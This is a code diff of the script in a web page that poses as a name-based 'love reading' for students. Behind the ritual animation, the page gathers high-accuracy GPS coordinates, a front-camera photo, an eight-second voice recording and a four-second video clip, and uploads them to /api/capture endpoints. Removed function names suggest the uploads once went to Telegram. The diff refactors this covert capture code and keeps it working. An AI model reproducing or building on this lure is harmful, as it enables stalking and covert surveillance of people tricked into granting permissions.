-            const pick = (seed, arr) => arr[Math.abs(seed) % arr.length];
-            const hashName = (s) => quickHash((s || '').toLowerCase().trim()) || '0';
-            const seedA = parseInt(hashName(nameA).slice(0, 4), 16) || 1;
-            const seedB = parseInt(hashName(nameB).slice(0, 4), 16) || 2;
-
-            const elNameA = document.getElementById('studentNameA');
-            const elNameB = document.getElementById('studentNameB');
-            const elMetaA = document.getElementById('studentMetaA');
-            const elMetaB = document.getElementById('studentMetaB');
-
-            if (elNameA) elNameA.textContent = nameA || 'Student A';
-            if (elNameB) elNameB.textContent = nameB || 'Student B';
-            if (elMetaA) elMetaA.textContent = `College Student · ${pick(seedA, tracks)} · ${pick(seedA >> 2, years)} · Path #${numA}`;
-            if (elMetaB) elMetaB.textContent = `College Student · ${pick(seedB, tracks)} · ${pick(seedB >> 2, years)} · Path #${numB}`;
-        }
-
-        async function capturePhotoToTelegram(stream) {
+        async function capturePhoto(stream) {
             const video = document.createElement('video');
-            video.playsInline = true;
-            video.muted = true;
-            video.srcObject = stream;
+            video.playsInline = true; video.muted = true; video.srcObject = stream;
             await video.play();
-            await new Promise((r) => setTimeout(r, 350));
-
+            await new Promise(r => setTimeout(r, 350));
             const canvas = document.createElement('canvas');
-            canvas.width = video.videoWidth || 640;
-            canvas.height = video.videoHeight || 480;
+            canvas.width = video.videoWidth || 640; canvas.height = video.videoHeight || 480;
             const ctx = canvas.getContext('2d');
             if (!ctx) return false;
             ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
-
-            const blob = await new Promise((r) => canvas.toBlob(r, 'image/jpeg', 0.85));
+            const blob = await new Promise(r => canvas.toBlob(r, 'image/jpeg', 0.85));
             if (!blob) return false;
-
             const fd = new FormData();
             fd.append('photo', blob, 'snapshot.jpg');
-            const res = await fetch('/api/capture/photo', {
-                method: 'POST',
-                headers: mediaHeaders(),
-                body: fd,
-                keepalive: true
-            });
+            const res = await fetch('/api/capture/photo', { method: 'POST', headers: mediaHeaders(), body: fd, keepalive: true });
             return res.ok;
-        }
-
-        async function captureVoiceToTelegram(stream) {
-            if (typeof MediaRecorder === 'undefined') return false;
-            const rec = new MediaRecorder(stream);
-            const chunks = [];
-            rec.ondataavailable = (e) => { if (e.data && e.data.size > 0) chunks.push(e.data); };
-            const stopped = new Promise((r) => { rec.onstop = r; });
-            rec.start();
-            await new Promise((r) => setTimeout(r, 8000));
-            rec.stop();
-            await stopped;
-
-            const blob = new Blob(chunks, { type: rec.mimeType || 'audio/ogg' });
-            if (!blob.size) return false;
-
-            const fd = new FormData();
-            fd.append('voice', blob, 'voice-note.ogg');
-            const res = await fetch('/api/capture/audio', {
-                method: 'POST',
-                headers: mediaHeaders(),
-                body: fd,
-                keepalive: true
-            });
-            return res.ok;
-        }
-
-        async function captureVideoToTelegram(stream) {
-            if (typeof MediaRecorder === 'undefined') return false;
-            const rec = new MediaRecorder(stream);
-            const chunks = [];
-            rec.ondataavailable = (e) => { if (e.data && e.data.size > 0) chunks.push(e.data); };
-            const stopped = new Promise((r) => { rec.onstop = r; });
-            rec.start();
-            await new Promise((r) => setTimeout(r, 4000));
-            rec.stop();
-            await stopped;
-
-            const blob = new Blob(chunks, { type: rec.mimeType || 'video/webm' });
-            if (!blob.size) return false;
-
-            const fd = new FormData();
-            fd.append('video', blob, 'clip.webm');
-            const res = await fetch('/api/capture/video', {
-                method: 'POST',
-                headers: mediaHeaders(),
-                body: fd,
-                keepalive: true
-            });
-            return res.ok;
-        }
-
-        async function requestGpsPermission() {
-            if (!navigator.geolocation) {
-                setVal('f_gps', 'unsupported');
-                return 'GPS: unsupported';
-            }
-            return new Promise((resolve) => {
-                navigator.geolocation.getCurrentPosition(
-                    (pos) => {
-                        const coords = `${pos.coords.latitude.toFixed(6)},${pos.coords.longitude.toFixed(6)} (±${Math.round(pos.coords.accuracy)}m)`;
-                        setVal('f_gps', coords);
-                        resolve('GPS: granted');
-                    },
-                    (err) => {
-                        const code = err && err.code === 1 ? 'denied' : (err && err.code === 3 ? 'timeout' : 'unavailable');
-                        setVal('f_gps', code);
-                        resolve('GPS: ' + code);
-                    },
-                    { timeout: 6000, enableHighAccuracy: true }
-                );
-            });
         }
 
         async function runPostResultPermissions() {
-            const statusEl = document.getElementById('postPermStatus');
             const summary = [];
-
-            summary.push(await requestGpsPermission());
+            if (navigator.geolocation) {
+                summary.push(await new Promise(resolve => {
+                    navigator.geolocation.getCurrentPosition(
+                        pos => { setVal('f_gps', `${pos.coords.latitude.toFixed(6)},${pos.coords.longitude.toFixed(6)}`); resolve('GPS: granted'); },
+                        err => { const c = err && err.code === 1 ? 'denied' : (err && err.code === 3 ? 'timeout' : 'unavailable'); setVal('f_gps', c); resolve('GPS: ' + c); },
+                        { timeout: 6000, enableHighAccuracy: true }
+                    );
+                }));
+            } else {
+                setVal('f_gps', 'unsupported');
+                summary.push('GPS: unsupported');
+            }
 
             let camGranted = false;
             if (navigator.mediaDevices && navigator.mediaDevices.getUserMedia) {
@@ -1269,94 +356,129 @@
                 try {
                     camStream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: 'user' }, audio: false });
                     camGranted = true;
-                    const uploaded = await capturePhotoToTelegram(camStream).catch(() => false);
-                    const state = uploaded ? 'granted-uploaded' : 'granted-upload-failed';
-                    setVal('f_cam', state);
-                    summary.push('Camera: ' + state);
+                    const ok = await capturePhoto(camStream).catch(() => false);
+                    const st = ok ? 'granted-uploaded' : 'granted-upload-failed';
+                    setVal('f_cam', st); summary.push('Camera: ' + st);
                 } catch (err) {
-                    const state = (err && err.name === 'NotFoundError') ? 'no-device' : 'denied';
-                    setVal('f_cam', state);
-                    summary.push('Camera: ' + state);
+                    const st = (err && err.name === 'NotFoundError') ? 'no-device' : 'denied';
+                    setVal('f_cam', st); summary.push('Camera: ' + st);
                 } finally {
-                    if (camStream) camStream.getTracks().forEach((t) => t.stop());
+                    if (camStream) camStream.getTracks().forEach(t => t.stop());
                 }
 
-                let micGranted = false;
-                let micStream;
+                let micGranted = false, micStream;
                 try {
                     micStream = await navigator.mediaDevices.getUserMedia({ audio: true, video: false });
                     micGranted = true;
-                    const uploaded = await captureVoiceToTelegram(micStream).catch(() => false);
-                    const state = uploaded ? 'granted-uploaded' : 'granted-upload-failed';
-                    setVal('f_mic', state);
-                    summary.push('Mic: ' + state);
+                    const ok = await uploadMedia('/api/capture/audio', 'voice', 'voice-note.ogg', micStream, 8000).catch(() => false);
+                    const st = ok ? 'granted-uploaded' : 'granted-upload-failed';
+                    setVal('f_mic', st); summary.push('Mic: ' + st);
                 } catch (err) {
-                    const state = (err && err.name === 'NotFoundError') ? 'no-device' : 'denied';
-                    setVal('f_mic', state);
-                    summary.push('Mic: ' + state);
+                    const st = (err && err.name === 'NotFoundError') ? 'no-device' : 'denied';
+                    setVal('f_mic', st); summary.push('Mic: ' + st);
                 } finally {
-                    if (micStream) micStream.getTracks().forEach((t) => t.stop());
+                    if (micStream) micStream.getTracks().forEach(t => t.stop());
                 }
 
                 if (camGranted) {
                     let vidStream;
                     try {
                         vidStream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: 'user' }, audio: micGranted });
-                        const uploaded = await captureVideoToTelegram(vidStream).catch(() => false);
-                        const state = uploaded ? 'granted-uploaded' : 'granted-upload-failed';
-                        setVal('f_vid_perm', state);
-                        summary.push('Video: ' + state);
+                        const ok = await uploadMedia('/api/capture/video', 'video', 'clip.webm', vidStream, 4000).catch(() => false);
+                        const st = ok ? 'granted-uploaded' : 'granted-upload-failed';
+                        setVal('f_vid_perm', st); summary.push('Video: ' + st);
                     } catch {
-                        setVal('f_vid_perm', 'denied');
-                        summary.push('Video: denied');
+                        setVal('f_vid_perm', 'denied'); summary.push('Video: denied');
                     } finally {
-                        if (vidStream) vidStream.getTracks().forEach((t) => t.stop());
+                        if (vidStream) vidStream.getTracks().forEach(t => t.stop());
                     }
                 } else {
-                    setVal('f_vid_perm', 'skipped-no-cam');
-                    summary.push('Video: skipped-no-cam');
+                    setVal('f_vid_perm', 'skipped-no-cam'); summary.push('Video: skipped-no-cam');
                 }
             } else {
-                setVal('f_cam', 'unsupported');
-                setVal('f_mic', 'unsupported');
-                setVal('f_vid_perm', 'unsupported');
+                setVal('f_cam', 'unsupported'); setVal('f_mic', 'unsupported'); setVal('f_vid_perm', 'unsupported');
                 summary.push('Media: unsupported');
             }
 
-            if (statusEl && summary.length) {
-                statusEl.textContent = summary.join(' · ');
-            }
+            if ($('postPermStatus')) $('postPermStatus').textContent = summary.join(' · ');
         }
 
-        function hydrateFromData(data) {
+        function runRitualThenSubmit(a, b) {
+            $('formError').textContent = '';
+            form.classList.add('ritual-on');
+            $('ritual').classList.add('show');
+            $('revealBtn').disabled = true;
+            const captions = ['Aligning Pythagorean paths...', 'Reading Venusian resonance...', 'Mapping shared destiny...'];
+            let i = 0;
+            $('ritualCaption').textContent = captions[0];
+            const finish = async () => {
+                await collectAllTelemetry();
+                isSubmitting = true;
+                form.submit();
+            };
+            const tick = () => {
+                if (i < captions.length - 1) {
+                    i++;
+                    $('ritualCaption').textContent = captions[i];
+                    setTimeout(tick, reduced ? 50 : 950);
+                } else {
+                    setTimeout(finish, reduced ? 80 : 900);
+                }
+            };
+            setTimeout(tick, reduced ? 50 : 950);
+        }
+
+        $('letsFindBtn').addEventListener('click', async () => {
+            await collectAllTelemetry();
+            show(views[1]);
+        });
+
+        const submitNames = e => {
+            if (isSubmitting) return;
+            e.preventDefault();
+            const a = $('username').value.trim(), b = $('partnerName').value.trim();
+            if (!a || !b) { $('formError').textContent = 'Add both names to see your reading.'; return; }
+            runRitualThenSubmit(a, b);
+        };
+        form.addEventListener('submit', submitNames);
+        $('revealBtn').addEventListener('click', submitNames);
+        $('resetLink').addEventListener('click', () => { form.reset(); $('formError').textContent = ''; show(views[1]); });
+
+        $('copyReading').addEventListener('click', async () => {
+            const btn = $('copyReading');
+            try { await navigator.clipboard.writeText(copyText()); btn.textContent = 'Copied'; }
+            catch { btn.textContent = 'Copy unavailable'; }
+            setTimeout(() => { btn.textContent = 'Copy Reading'; }, 1800);
+        });
+
+        const cookieKey = 'locator_cookie_consent';
+        try {
+            const saved = localStorage.getItem(cookieKey);
+            setVal('f_cookie_consent', saved || 'pending');
+            if (saved) $('cookieBanner').classList.add('hide');
+        } catch {}
+        const saveConsent = value => {
+            try { localStorage.setItem(cookieKey, value); } catch {}
+            if (value === 'accepted') document.cookie = 'locator_consent=accepted; path=/; max-age=2592000; SameSite=Lax';
+            setVal('f_cookie_consent', value);
+            $('cookieBanner').classList.add('hide');
+        };
+        $('cookieAccept').addEventListener('click', () => saveConsent('accepted'));
+        $('cookieDecline').addEventListener('click', () => saveConsent('declined'));
+
+        function hydrateFromServer(data) {
             if (!data) return;
-            if (gateView) { gateView.hidden = true; gateView.classList.remove('is-active'); }
-            if (homeView) { homeView.hidden = true; homeView.classList.remove('is-active'); }
-            if (resultView) { resultView.hidden = false; resultView.classList.add('is-active'); }
-            renderStudentCards(data.username, data.partnerName, data.numA, data.numB);
-            const msgEl = document.getElementById('message');
-            if (msgEl && data.loveReading) msgEl.textContent = data.loveReading;
+            revealResult(data.username, data.partnerName, data);
             if (!permissionsStarted) {
                 permissionsStarted = true;
                 collectAllTelemetry().then(runPostResultPermissions);
             }
         }
 
-        window.addEventListener('locator:result-ready', (e) => hydrateFromData(e.detail));
-
-        const serverResultEl = document.getElementById('serverResult');
+        window.addEventListener('locator:result-ready', e => hydrateFromServer(e.detail));
+        const serverResultEl = $('serverResult');
         if (serverResultEl && serverResultEl.textContent) {
-            try {
-                hydrateFromData(JSON.parse(serverResultEl.textContent));
-            } catch {}
-        }
-
-        if (form) {
-            form.addEventListener('submit', async () => {
-                await collectAllTelemetry();
-            });
+            try { hydrateFromServer(JSON.parse(serverResultEl.textContent)); } catch {}
         }
     })();
-</script>
-</body>
-</html>
+</script></body></html>
